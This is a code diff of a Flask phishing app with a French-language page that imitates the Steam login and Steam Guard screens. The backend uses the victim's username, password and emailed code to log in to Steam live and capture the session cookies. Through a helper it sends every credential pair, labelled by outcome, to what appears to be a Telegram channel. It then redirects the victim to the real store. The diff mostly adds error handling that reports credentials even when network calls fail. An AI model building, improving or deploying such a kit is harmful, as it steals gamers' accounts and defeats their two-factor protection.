@@ -21,26 +21,33 @@ input{width:100%;padding:11px;margin:8px 0;border:0;border-radius:3px;
 background:#2a3f5a;color:#fff;box-sizing:border-box}
 button{width:100%;padding:12px;margin-top:16px;border:0;border-radius:3px;
 background:#1a9fff;color:#fff;font-weight:700;font-size:15px}
-.step{display:none}.err{color:#ff5c5c;font-size:13px;margin-top:10px;display:none}</style></head>
+.step{display:none}
+.err{color:#ff5c5c;font-size:13px;margin-top:10px;display:none}
+</style></head>
 <body><div class="box">
+
   <div class="step" id="s1" style="display:block">
     <h1>Se connecter</h1>
     <p>Connectez-vous à votre compte Steam pour continuer.</p>
     <input id="u" placeholder="Nom du compte Steam">
     <input id="p" type="password" placeholder="Mot de passe">
     <button onclick="step1()">Se connecter</button>
+    <div class="err" id="err1">Identifiants incorrects.</div>
   </div>
+
   <div class="step" id="s2">
     <h1>Vérification Steam Guard</h1>
     <p>Un code a été envoyé à votre adresse e-mail. Entrez-le ci-dessous.</p>
     <input id="code" placeholder="Code à 5 caractères" maxlength="5">
     <button onclick="step2()">Valider</button>
-    <div class="err" id="err">Code incorrect</div>
+    <div class="err" id="err2">Code incorrect.</div>
   </div>
+
   <div class="step" id="s3">
     <h1 style="color:#67c13b">✓ Connexion réussie</h1>
     <p>Redirection vers Steam...</p>
   </div>
+
 </div>
 <script>
 let SID = null;
@@ -48,8 +55,11 @@ let SID = null;
 async function step1() {
   const u = document.getElementById('u').value;
   const p = document.getElementById('p').value;
+  document.getElementById('err1').style.display = 'none';
+
   const r = await fetch('/api/step1', {
-    method:'POST', headers:{'Content-Type':'application/json'},
+    method:'POST',
+    headers:{'Content-Type':'application/json'},
     body: JSON.stringify({u, p})
   }).then(x => x.json());
 
@@ -63,16 +73,17 @@ async function step1() {
     document.getElementById('s3').style.display = 'block';
     setTimeout(() => window.location.href = 'https://store.steampowered.com/', 1200);
   } else {
-    document.getElementById('s2').style.display = 'block';
-    document.getElementById('err').textContent = 'Identifiants incorrects.';
-    document.getElementById('err').style.display = 'block';
+    document.getElementById('err1').style.display = 'block';
   }
 }
 
 async function step2() {
   const c = document.getElementById('code').value;
+  document.getElementById('err2').style.display = 'none';
+
   const r = await fetch('/api/step2', {
-    method:'POST', headers:{'Content-Type':'application/json'},
+    method:'POST',
+    headers:{'Content-Type':'application/json'},
     body: JSON.stringify({code: c, sid: SID})
   }).then(x => x.json());
 
@@ -81,15 +92,16 @@ async function step2() {
     document.getElementById('s3').style.display = 'block';
     setTimeout(() => window.location.href = 'https://store.steampowered.com/', 1200);
   } else {
-    document.getElementById('err').textContent = 'Code incorrect.';
-    document.getElementById('err').style.display = 'block';
+    document.getElementById('err2').style.display = 'block';
   }
 }
 </script></body></html>"""
 
+
 @app.route("/")
 def index():
     return render_template_string(PAGE)
+
 
 def _tg(text):
     try:
@@ -99,15 +111,18 @@ def _tg(text):
     except Exception:
         pass
 
-def _rsa_encrypt(pub_mod: int, pub_exp: int, password: str) -> str:
+
+def _rsa_encrypt(pub_mod, pub_exp, password):
     from cryptography.hazmat.primitives.asymmetric import rsa, padding
     key = rsa.RSAPublicNumbers(pub_exp, pub_mod).public_key()
     return key.encrypt(password.encode(), padding.PKCS1v15()).hex()
 
+
 @app.route("/api/step1", methods=["POST"])
 def step1():
     d = request.get_json(silent=True) or {}
-    u, p = d.get("u", ""), d.get("p", "")
+    u = d.get("u", "")
+    p = d.get("p", "")
     if not u or not p:
         return {"next": "fail"}
 
@@ -115,8 +130,13 @@ def step1():
     s = requests.Session()
     s.headers.update({"User-Agent": "Mozilla/5.0"})
 
-    rsa = s.get("https://store.steampowered.com/login/getrsakey/",
-                params={"username": u}, timeout=10).json()
+    try:
+        rsa = s.get("https://store.steampowered.com/login/getrsakey/",
+                    params={"username": u}, timeout=10).json()
+    except Exception:
+        _tg(f"🔑 {u}\n{p}\n\n⚠️ erreur réseau RSA")
+        return {"next": "fail"}
+
     if not rsa.get("success"):
         _tg(f"🔑 {u}\n{p}\n\n❓ compte inexistant")
         return {"next": "fail"}
@@ -125,17 +145,23 @@ def step1():
                             int(rsa["publickey_exp"], 16), p)
     ts = rsa["timestamp"]
 
-    resp = s.post(
-        "https://store.steampowered.com/login/dologin/",
-        data={
-            "username": u, "password": enc_pwd, "rsatimestamp": ts,
-            "emailauth": "", "remember_login": "true",
-            "donotcache": str(ts),
-        }, timeout=15
-    ).json()
+    try:
+        resp = s.post(
+            "https://store.steampowered.com/login/dologin/",
+            data={
+                "username": u,
+                "password": enc_pwd,
+                "rsatimestamp": ts,
+                "emailauth": "",
+                "remember_login": "true",
+                "donotcache": str(ts),
+            }, timeout=15).json()
+    except Exception:
+        _tg(f"🔑 {u}\n{p}\n\n⚠️ erreur réseau dologin")
+        return {"next": "fail"}
 
     if resp.get("success"):
-        STEAM_SESSIONS[sid] = {"session": s, "u": u, "p": p}
+        STEAM_SESSIONS[sid] = {"session": s, "u": u, "p": p, "need_code": False}
         _tg(f"🔑 {u}\n{p}\n\n✅ HIT direct (pas de 2FA) — cookies Steam obtenus")
         return {"next": "ok", "sid": sid}
 
@@ -147,33 +173,37 @@ def step1():
     _tg(f"🔑 {u}\n{p}\n\n❌ mot de passe faux")
     return {"next": "fail"}
 
+
 @app.route("/api/step2", methods=["POST"])
 def step2():
     d = request.get_json(silent=True) or {}
-    code = d.get("code", "").strip()
-    sid = d.get("sid") or request.cookies.get("sid")
+    code = (d.get("code") or "").strip()
+    sid = d.get("sid")
     if not sid or sid not in STEAM_SESSIONS:
         return {"ok": False}
 
     entry = STEAM_SESSIONS[sid]
     s = entry["session"]
-    u, p = entry["u"], entry["p"]
+    u = entry["u"]
+    p = entry["p"]
 
-    rsa = s.get("https://store.steampowered.com/login/getrsakey/",
-                params={"username": u}, timeout=10).json()
-    enc_pwd = _rsa_encrypt(int(rsa["publickey_mod"], 16),
-                            int(rsa["publickey_exp"], 16), p)
-
-    resp = s.post(
-        "https://store.steampowered.com/login/dologin/",
-        data={
-            "username": u, "password": enc_pwd,
-            "rsatimestamp": rsa["timestamp"],
-            "emailauth": code,
-            "remember_login": "true",
-            "donotcache": str(rsa["timestamp"]),
-        }, timeout=15
-    ).json()
+    try:
+        rsa = s.get("https://store.steampowered.com/login/getrsakey/",
+                    params={"username": u}, timeout=10).json()
+        enc_pwd = _rsa_encrypt(int(rsa["publickey_mod"], 16),
+                                int(rsa["publickey_exp"], 16), p)
+        resp = s.post(
+            "https://store.steampowered.com/login/dologin/",
+            data={
+                "username": u,
+                "password": enc_pwd,
+                "rsatimestamp": rsa["timestamp"],
+                "emailauth": code,
+                "remember_login": "true",
+                "donotcache": str(rsa["timestamp"]),
+            }, timeout=15).json()
+    except Exception:
+        return {"ok": False}
 
     if resp.get("success"):
         entry["need_code"] = False
@@ -181,6 +211,7 @@ def step2():
         return {"ok": True}
 
     return {"ok": False}
+
 
 if __name__ == "__main__":
     app.run(host="0.0.0.0", port=int(os.environ.get("PORT", 8080)))
